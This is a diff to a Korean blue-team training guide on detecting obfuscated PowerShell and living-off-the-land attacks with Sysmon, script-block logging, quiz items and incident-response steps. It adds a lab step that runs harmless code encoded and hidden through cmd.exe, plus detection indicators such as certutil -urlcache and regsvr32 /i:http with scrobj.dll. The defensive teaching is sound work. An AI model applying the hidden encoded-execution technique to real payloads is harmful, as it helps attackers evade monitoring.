+| **승인된 Office 추가 기능·매크로, ERP 연동** | 예: 재무·물류팀의 오래된 엑셀 매크로가 `cmd.exe`로 `\\corp.local\netlogon\erp_sync.bat` 실행 | 부모·자식 조건은 유지하고 **정확한 전체 명령줄**이나 **서명**만 예외(5.2절 `filter` 예시). 그 밖의 인자(`-enc`, 외부 URL)가 붙으면 계속 고위험 경보. 매크로는 서명된 것만 허용하는 정책과 함께 운영 |
 | **IT 관리·배포 도구** (Intune, SCCM, RMM 에이전트) | 관리 에이전트가 `-EncodedCommand`를 정상적으로 씀 | 부모 프로세스(관리 에이전트 경로) + 서비스 계정 + 서명 조합으로 예외 |
+| **certutil의 인증서 폐기 목록 확인** | 룰 ③에서 `certutil.exe`가 공인 IP로 연결 | 대상이 알려진 인증기관(CA)의 CRL 주소이고 `-urlcache`·`-decode` 인자가 없으면 정상 |
 | **헬스체크 스크립트의 Defender 조회** | 룰 ②가 매일 울림 | 실행 서버·계정·스크립트 경로로 좁게 예외, 단독 경보는 낮은 심각도 유지 |
 | **개발자 PC** | 개발 도구가 cmd·PowerShell을 자주 실행 | 개발자 그룹을 따로 기준선화하되, Office 부모 룰은 예외 없이 유지 |
 
@@ -607,6 +775,21 @@ cmd.exe /c powershell.exe -NoProfile -EncodedCommand VwByAGkAdABlAC0ATwB1AHQAcAB
 
 세 번 모두 화면에는 똑같이 `LAB3-TEST: hello from the blue team lab`이 출력되어야 합니다. 마지막 줄의 Base64는 Lab 3-A의 `v3_encoded`와 같은 값입니다.
 
+**Step 3-2: 이중 난독화 (쪼개기 + 인코딩)를 PowerShell로 직접 만들어 실행**
+
+이번에는 명령 이름까지 쪼갠 코드를 만들고, PowerShell이 직접 Base64로 인코딩해 숨김 창으로 실행합니다.
+
+```powershell
+$code = '$x = "LAB3-"; $y = "TEST: double obfuscation"; &("Write-" + "Output") ($x + $y)'
+Set-Content -Path .\v4.ps1 -Value $code
+Get-FileHash .\v1.ps1, .\v4.ps1 | Format-Table Hash, Path
+
+$encoded = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($code))
+cmd.exe /c "powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand $encoded"
+```
+
+창이 숨겨져 있어서 화면에는 아무것도 보이지 않는 것이 정상입니다. 그래도 Step 4·5에서 Sysmon 1에는 `-WindowStyle Hidden -EncodedCommand`가, 4104에는 `&("Write-" + "Output")`처럼 **쪼갠 조각과 조합 방법이 그대로** 남은 것을 확인할 수 있습니다.
+
 **Step 4: Sysmon 1에서 계보 확인**
 
 ```powershell
@@ -629,6 +812,16 @@ Get-WinEvent -LogName 'Microsoft-Windows-PowerShell/Operational' -FilterXPath '*
   Where-Object ScriptBlock -like '*LAB3*' | Format-List
 ```
 
+빠르게 "최근 5분" 기록만 보고 싶다면 다음처럼 시간으로 거를 수도 있습니다.
+
+```powershell
+Get-WinEvent -FilterHashtable @{
+    LogName   = 'Microsoft-Windows-PowerShell/Operational'
+    Id        = 4104
+    StartTime = (Get-Date).AddMinutes(-5)
+} | Select-Object TimeCreated, Message | Format-List
+```
+
 **확인할 것 (결과는 환경에 따라 조금씩 다를 수 있습니다)**
 
 | 관찰 | 기대하는 모습 |
@@ -637,13 +830,14 @@ Get-WinEvent -LogName 'Microsoft-Windows-PowerShell/Operational' -FilterXPath '*
 | Sysmon 1, 세 번째 실행 | `ParentImage`가 `cmd.exe`, `CommandLine`은 읽을 수 없는 Base64 |
 | 4104 | 세 번째 실행에서도 `Write-Output "LAB3-TEST: …"`라는 **풀린 코드**가 보임 |
 | v2의 4104 | 변수에 나눠 담은 코드가 그대로 보임 → 표면 문자열은 달라도 결국 같은 `Write-Output` |
+| Step 3-2 | 화면엔 아무것도 안 보이지만 Sysmon 1에 `-WindowStyle Hidden`, 4104에 쪼갠 조각이 남음 |
 
 !!! tip "한 걸음 더"
     5.2절의 Sigma 룰 ①을 `sigma-cli`로 PowerShell `Get-WinEvent` 조건이나 Splunk 쿼리로 변환해 보고, 부모를 `WINWORD.EXE` 대신 `cmd.exe`로 바꾼 버전이 이 실습 로그에서 어떻게 걸리는지 확인해 보세요.
 
 **Step 6: 정리**
 
-스냅숏으로 되돌리거나, `Sysmon64.exe -u`로 Sysmon을 제거하고 레지스트리 키를 지웁니다.
+스냅숏으로 되돌리거나, `Sysmon64.exe -u`로 Sysmon을 제거하고 레지스트리 키와 `v1.ps1`·`v2.ps1`·`v4.ps1`을 지웁니다.
 
 ---
 
@@ -654,14 +848,15 @@ Get-WinEvent -LogName 'Microsoft-Windows-PowerShell/Operational' -FilterXPath '*
 | 순서 | 조치 | 구체적으로 | 왜 |
 |---|---|---|---|
 | 1 | **네트워크 격리 (전원은 끄지 않음)** | EDR의 호스트 격리 기능, 또는 호스트 방화벽으로 관리 채널만 남기고 차단 | 내부 확산과 외부 제어(C2) 통신을 끊되, 메모리 증거는 보존 |
-| 2 | **휘발성 증거 확보** | 휘발성이 높은 것부터: ① 메모리 덤프 ② 실행 중 프로세스·부모 관계·명령줄 ③ 네트워크 연결 ④ 로그인 세션 ⑤ 예약 작업·서비스 목록. EDR 라이브 대응이나 메모리 수집 도구(WinPmem, Magnet RAM Capture 등) 사용 | 재부팅하면 사라지는 증거부터 (RFC 3227의 '휘발성 순서') |
+| 2 | **휘발성 증거 확보** | 휘발성이 높은 것부터: ① 메모리 덤프 ② 실행 중 프로세스·부모 관계·명령줄 ③ 네트워크 연결(`netstat -ano`로 연결과 프로세스 ID 대응) ④ 로그인 세션 ⑤ 예약 작업·서비스 목록. EDR 라이브 대응이나 메모리 수집 도구(WinPmem, Magnet RAM Capture 등) 사용 | 재부팅하면 사라지는 증거부터 (RFC 3227의 '휘발성 순서') |
 | 3 | **로그 보존** | SIEM에 이미 수집된 Sysmon·4104·4688 확인, PC의 이벤트 로그 파일(.evtx) 사본 확보 | 공격자가 로그를 지우기 전에 |
 | 4 | **지속성 점검** | Run 레지스트리 키, 시작 프로그램 폴더, 예약 작업, 새 서비스(시스템 로그 7045), WMI 이벤트 구독(Sysmon 19~21), 변경된 로깅·Defender 설정 | 재부팅 후 다시 살아나는 장치 제거 |
-| 5 | **범위 확인** | 같은 부모-자식 계보, 같은 명령줄 패턴, 같은 첨부파일 이름이 다른 PC에도 있는지 헌팅 (5.4절 KQL ①) | 한 대만 감염된 게 아닐 수 있음 |
+| 5 | **범위 확인** | 같은 부모-자식 계보, 같은 명령줄 패턴, 같은 첨부파일 이름, 같은 외부 IP가 다른 PC에도 있는지 헌팅 (5.5절 KQL ①, 5.4절) | 한 대만 감염된 게 아닐 수 있음 |
+| 5-2 | **보안 센서 무결성 확인** | Sysmon 서비스가 돌고 있는지, 스크립트 블록 로깅 레지스트리 값이 여전히 1인지, EDR 에이전트가 정상 보고하는지, AMSI·Defender 설정이 바뀌지 않았는지 | 센서가 망가진 채 복구하면 다음 공격도 안 보임 |
 | 6 | **신뢰할 수 있는 이미지로 복구** | 표준 이미지로 재설치, 자격증명 재설정(그 PC에서 로그인한 계정), 강화 모니터링 | "청소했다"보다 "새로 깔았다"가 확실 |
 
 !!! abstract "5~7장 한 줄 정리"
-    **계보(Sysmon 1·4688) + 풀린 코드(4104) + 메모리 접근(Sysmon 8·10)**을 같은 PC·시각·프로세스로 묶어 본다. 의심되면 **끄지 말고 격리 → 메모리부터 확보 → 지속성 제거 → 범위 확인 → 재설치**.
+    **계보(Sysmon 1·4688) + 풀린 코드(4104) + 메모리 접근(Sysmon 8·10) + 외부 통신(Sysmon 3)**을 같은 PC·시각·프로세스로 묶어 본다. 의심되면 **끄지 말고 격리 → 메모리부터 확보 → 지속성 제거 → 범위 확인 → 재설치**.
 
 ---
 
@@ -702,6 +897,13 @@ Get-WinEvent -LogName 'Microsoft-Windows-PowerShell/Operational' -FilterXPath '*
 - C) 네트워크 격리(전원 유지) → 메모리 덤프와 프로세스·네트워크 연결 등 휘발성 증거 확보 → 로그 보존 → 지속성 점검 → 범위 확인 → 재설치
 - D) 사용자 계정 비밀번호만 바꾸고 계속 사용
 
+**Q6. 재무팀 PC에서 `regsvr32.exe`가 외부 공인 IP `198.51.100.77`의 443 포트로 직접 연결한 Sysmon 3 로그가 나왔습니다. 가장 적절한 판단은?**
+
+- A) `regsvr32.exe`는 Microsoft가 서명한 정상 파일이므로 무시한다.
+- B) 정상 업무에서 `regsvr32.exe`가 인터넷에 직접 나갈 일은 거의 없으므로, 같은 프로세스의 Sysmon 1 명령줄(`/i:http…`, `scrobj.dll`)과 부모 프로세스를 확인하고 2단계 페이로드 다운로드를 의심한다.
+- C) 443 포트는 HTTPS라 안전하므로 넘어간다.
+- D) 방화벽 로그만 보면 충분하다.
+
 ??? success "정답 및 해설 (펼치기)"
     **Q1 정답: B**
     AI 변형은 해시를 무한히 바꿀 수 있지만, 문서 프로그램이 스크립트 엔진을 띄우는 계보와 실행 직전에 풀린 코드는 바뀌지 않습니다.
@@ -723,6 +925,10 @@ Get-WinEvent -LogName 'Microsoft-Windows-PowerShell/Operational' -FilterXPath '*
     파일리스 공격의 핵심 증거는 메모리에 있으므로, 격리하되 전원을 유지한 채 휘발성이 높은 증거부터 확보해야 합니다.
     *오답 풀이:* A·B는 메모리 증거를 잃습니다. D는 감염된 PC를 그대로 씁니다.
 
+    **Q6 정답: B**
+    LOLBin은 서명된 정상 파일이라 파일만 봐서는 문제가 없지만, **무엇을 하느냐(외부 직접 연결)**가 이상합니다. 같은 프로세스 ID로 명령줄과 부모를 이어 보면 원격 스크립트릿을 불러온 것인지 확인할 수 있습니다.
+    *오답 풀이:* A는 LotL의 핵심을 놓칩니다. C는 포트가 아니라 어떤 프로세스가 연결했는지가 중요합니다. D는 어떤 프로세스였는지 알 수 없습니다.
+
 ## 부록 A. 용어집 { #glossary }
 
 | 용어 | 쉬운 설명 |
@@ -734,6 +940,9 @@ Get-WinEvent -LogName 'Microsoft-Windows-PowerShell/Operational' -FilterXPath '*
 | **CLM (Constrained Language Mode)** | 위험한 기능을 막은 PowerShell 제한 실행 모드 |
 | **EDR** | PC·서버의 행위를 기록·분석·차단하는 보안 제품 |
 | **엔트로피** | 문자열이 얼마나 무작위로 보이는지 나타내는 수치 |
+| **눈사태 효과** | 입력이 조금만 바뀌어도 해시 결과가 완전히 달라지는 성질 |
+| **메모리 패치** | 실행 중인 프로세스 메모리의 코드(예: AMSI 검사 함수)를 덮어써 동작을 바꾸는 것 |
+| **2단계 페이로드 (Stage 2)** | 처음 실행된 작은 코드가 외부에서 받아 오는 본격적인 악성 코드 |
 | **ETW** | 윈도우 내부 이벤트를 보안 도구로 전달하는 통로 |
 | **파일리스** | 디스크에 악성 파일을 남기지 않고 메모리에서 실행하는 방식 |
 | **LOLBin / LOLBAS** | 공격에 악용될 수 있는 윈도우 기본 프로그램 / 그 목록을 정리한 프로젝트 |
